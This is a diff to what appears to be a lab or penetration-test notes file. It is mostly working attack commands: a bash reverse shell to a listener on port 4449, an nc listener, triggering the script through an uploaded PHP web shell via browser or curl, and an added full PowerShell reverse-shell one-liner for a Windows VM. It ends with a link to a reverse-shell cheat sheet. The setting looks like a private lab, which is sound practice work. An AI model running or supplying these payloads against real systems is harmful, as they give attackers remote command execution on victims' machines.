@@ -13,4 +13,13 @@ the script **al.sh** containing: `/bin/bash -i >& /dev/tcp/10.0.99.49/4449 0>&1`
 once again `nc -nlvp 4449` was used to listen 
 using a browser `http://10.0.5.25/upload/al.php?cmd=/bin/bash+al.sh` could be entered to execute the script or `curl -X GET "http://10.0.5.25/upload/al.php?cmd=./al.sh"` from the cmd line
 
+To do this same connection to the windows vm
+
+```
+powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.159',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; 
+while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = 
+(iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = 
+([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
+```
+
 https://highon.coffee/blog/reverse-shell-cheat-sheet/
